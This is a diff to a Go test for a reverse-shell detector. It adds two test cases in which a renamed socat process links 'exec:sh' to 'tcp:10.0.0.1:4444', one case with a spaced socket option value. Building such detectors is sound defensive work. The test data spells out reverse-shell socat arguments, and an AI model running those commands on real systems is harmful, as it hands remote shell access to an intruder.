@@ -434,6 +434,10 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed socat as argv", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", "exec:sh -i")}, wantCount: 1},
 		{name: "renamed socat with the EXEC: address first", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444")}, wantCount: 1},
 		{name: "renamed socat with address options", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,reuseaddr", "exec:sh")}, wantCount: 1},
+		// A socat option value may carry spaces; only the address part, up to the
+		// first comma, must be one word (socat refuses whitespace in it).
+		{name: "renamed socat with an option value carrying a space", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y")}, wantCount: 1},
+		{name: "renamed socat with a spaced option value and the address first", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y", "exec:sh")}, wantCount: 1},
 	}
 
 	for _, tt := range tests {
